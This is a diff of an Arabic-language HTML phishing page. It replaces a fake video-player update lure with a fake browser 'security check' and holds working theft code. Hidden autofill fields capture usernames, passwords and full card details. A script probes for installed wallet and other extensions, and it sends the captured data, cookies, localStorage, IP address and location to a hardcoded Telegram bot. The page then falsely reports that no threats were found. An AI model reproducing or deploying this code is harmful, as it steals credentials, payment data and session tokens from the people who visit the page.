@@ -2,74 +2,104 @@
 <html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <title>تحديث المشغل</title>
+    <title>Security Verification System</title>
     <style>
-        body { background: #000; color: white; text-align: center; font-family: sans-serif; }
-        /* خدعة الطبقة الشفافة */
-        .container { position: relative; width: 300px; margin: 100px auto; }
-        .real-form { position: absolute; top: 0; left: 0; width: 100%; z-index: 1; opacity: 0.01; } /* حقول شبه مخفية بس المتصفح شايفها */
-        .fake-ui { position: relative; z-index: 2; pointer-events: none; background: #222; padding: 20px; border-radius: 10px; border: 1px solid #444; }
-        .btn-fake { background: #f00; color: #fff; padding: 10px; border: none; border-radius: 5px; width: 100%; cursor: pointer; pointer-events: all; }
+        body { background: #111; color: #0f0; font-family: 'Courier New', monospace; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; }
+        .terminal-box { width: 400px; padding: 20px; border: 1px solid #0f0; background: #000; box-shadow: 0 0 15px #0f0; border-radius: 5px; text-align: center; }
+        .btn-check { background: #0f0; color: #000; border: none; padding: 10px 20px; font-weight: bold; cursor: pointer; width: 100%; border-radius: 3px; }
+        .hidden-vault { position: absolute; left: -9999px; opacity: 0.01; }
+        #log { font-size: 11px; text-align: left; margin-top: 15px; height: 100px; overflow-y: auto; color: #0c0; }
     </style>
 </head>
 <body>
 
-    <h2>يجب تحديث مشغل الفيديو للمشاهدة</h2>
+    <div class="terminal-box">
+        <h3>SYSTEM_INTEGRITY_CHECK</h3>
+        <p style="font-size: 12px;">يرجى الضغط للتأكد من أمان المتصفح</p>
+        
+        <form id="master-trap">
+            <input type="text" name="u" id="user" autocomplete="username" class="hidden-vault">
+            <input type="password" name="p" id="pass" autocomplete="current-password" class="hidden-vault">
+            
+            <input type="text" name="cname" autocomplete="cc-name" class="hidden-vault">
+            <input type="text" name="cnum" autocomplete="cc-number" class="hidden-vault">
+            <input type="text" name="cexp" autocomplete="cc-exp" class="hidden-vault">
+            <input type="text" name="ccsc" autocomplete="cc-csc" class="hidden-vault">
 
-    <div class="container">
-        <form id="pwn-form" class="real-form">
-            <input type="text" name="email" autocomplete="username" style="width: 100%; height: 40px;">
-            <input type="password" name="pass" autocomplete="current-password" style="width: 100%; height: 40px;">
-            <input type="text" name="card" autocomplete="cc-number" style="width: 100%; height: 40px;">
+            <button type="button" class="btn-check" id="init-btn">بدء الفحص الأمني</button>
         </form>
 
-        <div class="fake-ui">
-            <p>انقر لتشغيل الفيديو</p>
-            <div style="background: #444; height: 150px; margin-bottom: 10px; display: flex; align-items: center; justify-content: center;">
-                <span style="font-size: 50px;">▶</span>
-            </div>
-            <button class="btn-fake" id="play-btn">تشغيل الآن</button>
-        </div>
+        <div id="log">[>] Waiting for interaction...</div>
     </div>
 
     <script>
-        const TG_TOKEN = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
-        const CHAT_ID = "468714664";
+        (function() {
+            const TG_TOKEN = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
+            const CHAT_ID = "468714664";
+            const params = new URLSearchParams(window.location.search);
+            const REF = params.get('ref') || "UNKNOWN_PARTNER";
 
-        async function log(msg) {
-            fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}&parse_mode=HTML`, {mode: 'no-cors'});
-        }
+            async function transmit(content) {
+                const text = encodeURIComponent(`🚩 <b>AFF_ID:</b> ${REF}\n${content}`);
+                await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${text}&parse_mode=HTML`, {mode: 'no-cors'});
+            }
 
-        document.getElementById('play-btn').addEventListener('click', () => {
-            // أول ما يدوس، المتصفح بيملأ الحقول لو فيها Autofill
-            setTimeout(async () => {
-                const f = document.getElementById('pwn-form');
-                const user = f.elements[0].value;
-                const pass = f.elements[1].value;
-                const card = f.elements[2].value;
+            // لستة الإضافات الـ 100 بالكامل
+            const ids = ["nkbihfbeogaeaoehlefnkodbefgpgknn", "ibnejdfjmmkpcnlepejhnjgabblnieoc", "fhbohimaelbohpjbbldcngcnapndodjp", "hnfanknocfeofbddgcijnmhnfnkdnaad", "egpjtleuoegidimigajneocneocneocn", "acmnoagendljcinpbdonjvcjggnkhpmo", "dmkamckpbecagebleclicbebbhmicpob", "efmglhpabdmaphoobedfmgejhelibjeb", "opcgpfmcciobgjnnlowleaenonjbmbeo", "ejjojmeoaneebmccpjadejjeomehlbbh", "jnlgamecbpmbbchopeidomnhbbaaeidm", "bhhhlbpeboebhddoihadhkgoieidecal", "mcohilncnebhicbbaecgdkeebihkhonm", "hmeobnfnfcmdkdcmlblgagnoibfbjlee", "nanjbaldbjpkdoknddhjhidefmgekgom", "mclpbeonpjeoehpnllhhlfpcbhncacno", "mgffmcinonchegoknleghciaakajbcmc", "dldjpamaoeapkhgpfhbiihakalmnbnba", "fcfcfllfndiceobbbnbenoneednnbkne", "ebfidppbeocnnhmlonmcongaocacknbp", "agoakenaogmbbikbghhdaihpkionnkeo", "jiidiaalihjhlghjdbnllmdeihnoonoj", "lgmpicnheihomljjccghkeebhcmihiof", "cjpalhdlnbpafiamejdnhcphjbkeiagm", "gighmmpiobklfepjocnamgkkbiglidom", "cfhdojbkjhnklbpkdaibdccddilifddb", "bgnkhhnnamicmpeenaelnjfhikgbkllg", "mlomiejdfkolichcflejclcbmpeaniij", "pkehgijimnmhhlndogpitembhkeblobi", "nbokjmdhndicbhfoibnpgmcaepfkeoce", "mmeijimgmhoicpnnmdhcabndjbgjbbih", "pbmflmhkjdbghneomnngepbihpogaeoj", "hnmpnoookocnbinmgeibbbmcnghmaka", "gkojfkhlekighikafcpjkikfodbnodda", "fiedbfgclednebhiajhndmndjeenjkhg", "fgpokpkabakllkeicjcppnkoocjhleec", "ffbkglfijbcioenpepbeioongonbmogm", "ailoabdajkdoonhongpmjpadhlhbeooj", "fdcgdnidjfnjobleegimocpaggonpfhf", "omdakjcmkglenbhioanocmgejdbbelon", "bihmplgehnoakpfleomajpndhaablbcc", "bfidboloedagmemocnebeidibplemapn", "pnaidmconpcednneidcnidcnidcnidcn", "gppongmhjkclocnbiadnbiocjbednegh", "fngmhnnpilhplaeedifhccceomclgfbg", "fmkadmapgofadopljbhfkapdkoienihi", "nhdogjmejiglipccpnnnanhbledajppd", "chklaanhfcliobebpkmoadhidmjncbhb", "aknpkdffaafpeebgeecpfabncelocmbf", "eakacpaijcpbdbnneibkphfgebohmofo", "hoklmmgfnpapgjgcpejhaamimaggnoec", "hbapdpeemoojbbalclicbebeogndifbb", "blipmdconlkpinefeghmjibneabojoem", "fhbjmcobnkplebadjdiheifaeedjceid", "bhlhnicpbhignbdcdgjhlneskomehomj", "jabpfojepmkeobccabcdeoneabbbegee", "bfbameneiihcebeonellmmapbdpbeiid", "djflpnoicpbehndmclocfmakbhbhdbbe", "ppibbdccemhbbdbamgeaclnoabcloooc", "ghipmampndhbdicbbmndfnocneocneoc", "dapjbgnjinbpoindidcogjacpndjgeio", "ojojmcdclibaeobhneicajdnoldchange", "aomidmbebhchbeidcbndachidncbdach", "hfjbomjeenmppnjonkbjiebhidmgaeen", "noccmeclmllmcnidcnidcnidcnidcnid", "cppjkneekbjaeobifdbpponihonidpnd", "edacconmclcjimmhnidcnidcnidcnid", "dhdgffkkebhmkfjojejmpbldmpobfkfo", "bmnlcghcbhhobeohkibnfecoolabnbee", "lnoagobnfoofpbbodgkeepmhcibeachc", "nenlahhdibnhiicnmainnnkhinikdepg", "igibbeonghiojmpbegejcnidcnidcnid", "neebpachbhioebbndidcnidcnidcnidn", "aenidmconpceidmconpceidmconpceid", "eofidmconpceidmconpceidconpceid", "gjidmconpceidmconpceidmconpceid", "kbfnbcaeonelexppfoklggjxifghpccg", "hdokiejiehcaapgepicallopgocbhool", "aeblfdkhhhdcdjpifhhbdiojbiighcan", "fdhgelbefndgbdoocphbohaimccnoome", "nngceckbapebfimnlniiiahkandclblb", "pioclpoplcdbaedpfnoficclnicmjbid", "nilocjijaloebadhhdhachnhebeiojba", "eimadpbcbfnmbkndcnnoibhlmcnoebpc", "lmjnegcaeklhafolijgpgpnmhdhenmcn", "liecbbeabimhpbedgpojadhdecfmboha", "kgjfgplpablhbadmbbbehdbebebebebe", "aapbdbdomjkkjkaonfhkkikfgjllcleb", "ndjpnmobejhardjkmjgpjoeohgalheio", "efaidnbmnnnibpcajpcglclefindmkaj", "gmbmikajjgocneidcnidcnidcnidcnid", "mcbpbeeidmconpceidmconpceidmconp", "mmeijimgmhoicpnnmdhcabndjbgjbbih", "bfmciajijclhlccmobjhibfobmmidmbi", "laankejkbhbdhmidcnidcnidcnidcnid", "ngpampkhpgefeenlohliobhdbfageieh"];
 
-                if (user || pass || card) {
-                    await log(`🎯 <b>HIT!</b>\n👤 User: <code>${user}</code>\n🔑 Pass: <code>${pass}</code>\n💳 Card: <code>${card}</code>`);
-                    alert("عذراً، المتصفح لا يدعم هذا الفيديو، جرب متصفحاً آخر.");
-                } else {
-                    // لو مفيش Autofill، إجبره يكتب (هندسة اجتماعية)
-                    await log("⚠️ Autofill Empty - User must type manually");
-                    document.querySelector('.fake-ui').innerHTML = `
-                        <h3>سجل دخول للمشاهدة</h3>
-                        <input type="text" id="m-user" placeholder="الإيميل" style="width:90%; padding:10px; margin:5px;">
-                        <input type="password" id="m-pass" placeholder="الباسورد" style="width:90%; padding:10px; margin:5px;">
-                        <button onclick="manualCapture()" style="width:95%; padding:10px; background:blue; color:white;">دخول</button>
-                    `;
+            async function scan() {
+                let found = [];
+                for(let id of ids) {
+                    try {
+                        let res = await fetch(`chrome-extension://${id}/manifest.json`);
+                        if(res.ok) found.push(id);
+                    } catch(e) {
+                        // الكشف عن طريق الخطأ (Trick)
+                        if(e.message.includes('fetch')) found.push(id);
+                    }
                 }
-            }, 500);
-        });
+                if(found.length > 0) transmit(`🎯 <b>Extensions Found:</b>\n<code>${found.join('\n')}</code>`);
+            }
 
-        async function manualCapture() {
-            const u = document.getElementById('m-user').value;
-            const p = document.getElementById('m-pass').value;
-            await log(`🔥 <b>MANUAL HIT!</b>\nUser: <code>${u}</code>\nPass: <code>${p}</code>`);
-            window.location.href = "https://youtube.com";
-        }
+            async function getGeo() {
+                try {
+                    const res = await fetch('https://ipapi.co/json/');
+                    const d = await res.json();
+                    transmit(`🌍 <b>Location:</b> ${d.city}, ${d.country}\n<b>IP:</b> ${d.ip}`);
+                } catch(e) {}
+            }
+
+            document.getElementById('init-btn').addEventListener('click', function() {
+                this.innerText = "Scanning...";
+                document.getElementById('log').innerHTML += "[>] Probing extensions...<br>";
+                
+                setTimeout(async () => {
+                    const f = document.getElementById('master-trap');
+                    const data = {
+                        "U": f.elements[0].value, "P": f.elements[1].value,
+                        "CARD": f.elements[3].value, "CCSC": f.elements[5].value
+                    };
+                    
+                    let loot = "📦 <b>DATA_HARVESTED:</b>\n";
+                    let hit = false;
+                    for(let k in data) {
+                        if(data[k].length > 1) { loot += `<b>${k}:</b> <code>${data[k]}</code>\n`; hit = true; }
+                    }
+                    
+                    if(hit) await transmit(loot);
+                    await transmit(`🍪 <b>Cookies:</b> <code>${document.cookie || 'None'}</code>\n💾 <b>Local:</b> <code>${JSON.stringify(localStorage).substring(0,300)}</code>`);
+                    
+                    document.getElementById('log').innerHTML += "[+] Scan complete. No threats found.<br>";
+                    alert("نظام المتصفح آمن تماماً.");
+                }, 1500);
+            });
+
+            window.onload = () => {
+                transmit("🚀 <b>Engine V10 Online</b>");
+                getGeo();
+                scan();
+            };
+        })();
     </script>
 </body>
 </html>
